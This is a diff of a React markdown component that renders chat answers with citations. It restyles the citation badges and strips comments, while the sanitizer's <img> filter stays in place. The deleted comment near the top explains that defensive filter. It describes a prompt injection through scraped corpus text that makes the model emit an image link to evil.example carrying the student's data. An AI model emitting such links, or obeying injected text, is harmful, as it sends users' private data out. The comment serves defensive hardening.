@@ -7,18 +7,6 @@ import { CodeBlock } from "@/components/ui/code-block"
 import { Citation } from "@/lib/chat-types"
 import { useDocumentViewer } from "@/hooks/use-document-viewer"
 
-// Allow fragment-only hrefs (#citation-N) through the sanitizer.
-// Also allow className on all elements for our highlight plugin.
-//
-// No <img>: this renders model output. An <img src> makes the browser fetch an
-// arbitrary URL the moment the message renders, so a prompt injection (e.g. via
-// scraped corpus text) could have the model emit ![x](https://evil.example/?d=…)
-// with the student's own data in the query string and exfiltrate it with no
-// click. next.config.mjs's CSP (img-src 'self' data: blob:) already makes the
-// browser refuse cross-origin images, so this is defense in depth: it removes
-// the channel at the source instead of depending on that header always being
-// present and enforced. Chat answers never need images. (The document viewer
-// opts out of sanitizing and is unaffected.)
 const sanitizeSchema = {
   ...defaultSchema,
   tagNames: (defaultSchema.tagNames ?? []).filter((tag) => tag !== "img"),
@@ -40,20 +28,17 @@ interface MarkdownContentProps {
   sanitize?: boolean
 }
 
-
-
 // eslint-disable-next-line @typescript-eslint/no-explicit-any
 function shouldHighlight(node: any, highlightStart?: number, highlightEnd?: number) {
-  if (!node || !node.position || !highlightStart) return undefined;
-  const start = node.position.start.line;
-  const end = node.position.end.line;
-  const targetEnd = highlightEnd ?? highlightStart;
-  if (start <= targetEnd && end >= highlightStart) return "true";
-  // Proximity fallback for single-line targets that sit right beside a block
+  if (!node || !node.position || !highlightStart) return undefined
+  const start = node.position.start.line
+  const end = node.position.end.line
+  const targetEnd = highlightEnd ?? highlightStart
+  if (start <= targetEnd && end >= highlightStart) return "true"
   if (targetEnd === highlightStart && start - 1 <= highlightStart && end + 1 >= highlightStart) {
-    return "true";
+    return "true"
   }
-  return undefined;
+  return undefined
 }
 
 function InlineCitation({ index, citation }: { index: number; citation: Citation }) {
@@ -62,7 +47,7 @@ function InlineCitation({ index, citation }: { index: number; citation: Citation
 
   if (!hasSource) {
     return (
-      <span className="inline-flex items-center justify-center rounded-full bg-theme-gray/80 px-1.5 py-0.5 text-[10px] font-medium text-neutral-400 mx-0.5">
+      <span className="mx-0.5 inline-flex items-center justify-center rounded-full border border-[#dce6f7] bg-[#eff5ff] px-1.5 py-0.5 text-[10px] font-semibold text-[#475d85]">
         {index}
       </span>
     )
@@ -83,7 +68,7 @@ function InlineCitation({ index, citation }: { index: number; citation: Citation
         prefetchDocument(viewerTarget)
       }}
       onClick={() => openDocument(viewerTarget)}
-      className="inline-flex items-center justify-center rounded-full bg-theme-gray px-1.5 py-0.5 text-[10px] font-medium text-theme-yellow hover:bg-theme-gray-light hover:text-neutral-100 transition-colors mx-0.5 cursor-pointer"
+      className="mx-0.5 inline-flex cursor-pointer items-center justify-center rounded-full border border-blue-200 bg-blue-50 px-1.5 py-0.5 text-[10px] font-semibold text-[#1d4ed8] transition-colors hover:bg-[#2563eb] hover:text-white"
       aria-label={`View source: ${citation.title ?? citation.file}`}
     >
       {index}
@@ -97,7 +82,6 @@ function processCitationChildren(children: React.ReactNode, citations?: Citation
   return React.Children.map(children, (child, i) => {
     if (typeof child !== "string") return child
 
-    // Regex to match [1], [2], etc.
     const parts = child.split(/(\[\d+\])/g)
     return parts.map((part, idx) => {
       const match = part.match(/^\[(\d+)\]$/)
@@ -117,7 +101,6 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
 
   React.useEffect(() => {
     if (highlightStart) {
-      // Small timeout ensures the DOM has rendered and slide-in sheet transition is underway
       const timer = setTimeout(() => {
         const el = containerRef.current?.querySelector("[data-highlighted='true']")
         if (el) {
@@ -132,12 +115,11 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
   const rehypePlugins = sanitize ? [[rehypeSanitize, sanitizeSchema]] as any : []
 
   return (
-    <div ref={containerRef} className="chat-v2-prose prose prose-invert max-w-none">
+    <div ref={containerRef} className="chat-v2-prose max-w-none">
       <ReactMarkdown
         remarkPlugins={[remarkGfm]}
         rehypePlugins={rehypePlugins}
         components={{
-          // Process inline [N] citations inside paragraph text.
           p({ node, children, ...props }) {
             return <p {...props} data-highlighted={shouldHighlight(node, highlightStart, highlightEnd)}>{processCitationChildren(children, citations)}</p>
           },
@@ -155,7 +137,6 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
           ol: ({ node, ...props }) => <ol {...props} data-highlighted={shouldHighlight(node, highlightStart, highlightEnd)} />,
           blockquote: ({ node, ...props }) => <blockquote {...props} data-highlighted={shouldHighlight(node, highlightStart, highlightEnd)} />,
           table: ({ node, ...props }) => <table {...props} data-highlighted={shouldHighlight(node, highlightStart, highlightEnd)} />,
-          // Also handle any that survived as markdown links (backup).
           a({ href, children, ...props }) {
             if (href?.startsWith("#citation-")) {
               const index = parseInt(href.replace("#citation-", ""), 10)
@@ -170,7 +151,6 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
               </a>
             )
           },
-          // `node` is destructured only so react-markdown's AST node isn't spread onto the DOM.
           // eslint-disable-next-line @typescript-eslint/no-unused-vars
           code({ node, className, children, ...props }) {
             const match = /language-(\w+)/.exec(className || "")
@@ -196,4 +176,3 @@ function MarkdownContentInner({ content, citations, highlightStart, highlightEnd
 }
 
 export const MarkdownContent = React.memo(MarkdownContentInner)
-
